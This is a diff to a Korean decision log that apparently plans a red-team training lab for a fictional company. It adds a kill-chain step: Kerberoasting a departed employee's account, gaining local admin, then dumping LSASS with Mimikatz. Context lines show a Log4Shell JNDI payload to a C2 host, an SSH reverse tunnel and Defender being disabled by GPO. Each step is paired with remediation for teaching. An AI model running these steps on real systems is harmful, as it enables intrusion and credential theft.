@@ -57,6 +57,7 @@ flowchart LR
 | D-32 | 1단계 JNDI 콜백 수신 경로 (C2 EC2) | 전용 C2 EC2(`skylogis-c2-ec2`, `t3.micro`, Ubuntu 24.04, 8 GB) `skylogis-pub-2a` 서브넷, EIP 할당. Kali → C2 EC2 SSH 리버스 터널(`ssh -R 1389:localhost:1389 -R 8888:localhost:8888 -R 4444:localhost:4444 ubuntu@<C2_EIP>`), 웹 EC2 → C2 EC2는 VPC 로컬 경로(`10.30.0.0/16 → local`). SG `skylogis-c2-sg`: 인바운드 SSH 22 ← Kali IP `/32`, 1389·8888·4444 ← `skylogis-web-sg`. `sshd_config`에 `GatewayPorts yes`. IAM 역할 없음. JNDI 페이로드 `${jndi:ldap://<C2_PRIVATE_IP>:1389/...}`. 실습 종료 후 즉시 terminate | 교육장 공유기 포트포워딩(NAT 뒤 Kali 직접 수신 불가), 핫스팟 공인 IP(불안정), GW EC2 경유(VPN 전용 역할 훼손), Kali를 WireGuard 피어로 추가(관제망·공격망 경계 훼손) | 사용자 확정(2026-12-05). APT 공격자가 자체 C2 인프라를 운영하는 현실적 시나리오에 가장 부합 |
 | D-33 | 피싱 수신 직원 | `EMP-014` 강현우(`kang.hw@skylogis.co`, 경영지원팀 `GG_Finance`). `SKY-PC01` 일상 로그온 사용자. 결산 실무 담당으로 피싱 프리텍스트("결산 누락분 긴급 요청")에 자연스러운 수신자 | 경영지원팀 `EMP-013`~`EMP-017` 나머지 4명 | 사용자 확정(2026-12-05). 결산 실무 담당 직원이 가장 자연스러운 표적 |
 | D-34 | Defender 상태 (`SKY-PC01`·`SKY-DC01`) | GPO로 **실시간 보호 끔**(`DisableRealtimeMonitoring = 1`). "보안 솔루션 미도입 중소기업" 설정 미흡 재현. 5단계 재발방지에서 실시간 보호 복원 + 정책 감사 항목으로 전환 | 실습 폴더 예외(예외 경로 사전 지정 필요, 예상 못한 차단 위험), Defender 유지(Mimikatz·SharpHound 등 3단계 도구 차단으로 킬체인 단절) | 사용자 확정(2026-12-05). 탐지 주체는 Wazuh+Suricata이며 Defender가 아님. 엔드포인트 보안 미도입이 진단 항목(ISMS-P 2.10.9) |
+| D-35 | LSASS 덤프용 로컬 관리자 확보 경로 | `GG_ITOps` AD 그룹을 `SKY-PC01` 로컬 Administrators에 GPO 제한 그룹(`Restricted Groups`)으로 추가. 3단계에서 Kerberoasting으로 크랙한 `EMP-011`(퇴사자, `GG_ITOps` 소속)의 자격증명으로 `runas` → 로컬 관리자 권한 획득 → Mimikatz LSASS 덤프. 5단계 재발방지: LAPS 도입 + GPO 제한 그룹 정리 + 퇴사자 계정 회수 | ② 수신 직원(`EMP-014`)에게 로컬 관리자 직접 부여(크랙 결과 불필요, 킬체인 단절), ③ IT 관리자 도메인 세션 잔존(Token Impersonation, 별도 도구·복잡도 증가) | 사용자 확정(2026-12-05). Kerberoasting → 크랙 → 로컬관리자 → LSASS 연쇄가 가장 자연스럽고, 퇴사자 계정 미회수의 위험을 직접 증명(ISMS-P 2.2.5·2.5.1) |
 
 ## 2. 미정 사항 (O-xx) — 담당자 확정 필요
 
@@ -77,7 +78,7 @@ stateDiagram-v2
 | O-01 | 2단계 피싱 메일 전달 경로 (외부 Kali → `SKY-DC01` hMailServer SMTP) | R-ATK | ① 장악한 웹 EC2 경유 + `OPT_WG` `10.30.20.10→10.20.30.10:25` 허용(포털 알림 메일 업무로 정당화) ② `SKY-FW01` WAN 25 포트포워딩(계획서 v2.0 10장 'WAN 직접 노출 금지'와 충돌) ③ 업무망 내부 발송 모사 | `02-attack/stage2`, `01-infra/onprem-pfsense-suricata` | 미정 |
 | O-02 | 5단계 고객정보 덤프 경로 (DA 장악 후 `shipment_recipients` 접근) | R-ATK | ① DC의 `svc_backup` 백업 예약작업에 DB 백업 계정 평문 → 서버망에서 3306 직접 덤프 ② `SKY-API01`의 `customer_api` 자격증명 탈취 ③ `SKY-DB01` OS 접근 후 로컬 관리자 덤프 | `02-attack/stage5`, `01-infra/onprem-servers-dc-db-api` | 미정 |
 | O-03 | 피싱 수신 직원 (`SKY-PC01` 사용자) | R-ATK | — | `accounts-registry`, `stage2` | 종결 → D-33 |
-| O-04 | 업무 PC에서 LSASS 덤프에 필요한 로컬 관리자 권한 확보 경로 | R-ATK + R-WIN | ① `GG_ITOps`(→ `EMP-011`)가 PC 로컬 Administrators ② 수신 직원에게 로컬 관리자 부여(설정 미흡) ③ IT 관리자 도메인 세션 잔존 | `stage3`, `onprem-workstation-sky-pc01` | 미정 |
+| O-04 | 업무 PC에서 LSASS 덤프에 필요한 로컬 관리자 권한 확보 경로 | R-ATK + R-WIN | ① `GG_ITOps`(→ `EMP-011`)가 PC 로컬 Administrators ② 수신 직원에게 로컬 관리자 부여(설정 미흡) ③ IT 관리자 도메인 세션 잔존 | `stage3`, `onprem-workstation-sky-pc01` | 종결 → D-35 |
 | O-05 | 모기업 제출 결산 파일 위치·제출 경로 | R-ATK | ① `\\SKY-DC01\Finance` 공유 폴더 ② `SKY-PC01` 로컬 ③ 메일 첨부 발송 모사 | `stage4`, `integrity-wateringhole` | 미정 |
 | O-06 | 1단계 JNDI 콜백(LDAP 1389·HTTP·리버스셸) 수신 경로 — Kali가 교육장 NAT 뒤에 있음 | R-ATK + R-AWS | — | `stage1`, `cloud-aws-web-dmz` | 종결 → D-32 |
 | O-07 | 5단계 유출 채널 (`nc` / `curl` / DNS 터널링) 출발 호스트·도착지 | R-ATK | O-02 결정에 종속 | `stage5`, `suricata-wazuh-rules` | 미정 |
@@ -114,3 +115,4 @@ stateDiagram-v2
 | 2026-12-05 | D-32 C2 EC2 콜백 경로 확정(O-06 종결): 전용 `skylogis-c2-ec2` + SSH 리버스 터널 | R-DOC |
 | 2026-12-05 | D-33 피싱 수신 직원 확정(O-03 종결): `EMP-014` 강현우 | R-DOC |
 | 2026-12-05 | D-34 Defender 실시간 보호 끔 확정(O-08 종결): GPO `DisableRealtimeMonitoring` | R-DOC |
+| 2026-12-05 | D-35 LSASS 로컬 관리자 경로 확정(O-04 종결): `GG_ITOps` → 로컬 Administrators + 크랙한 `EMP-011` | R-DOC |
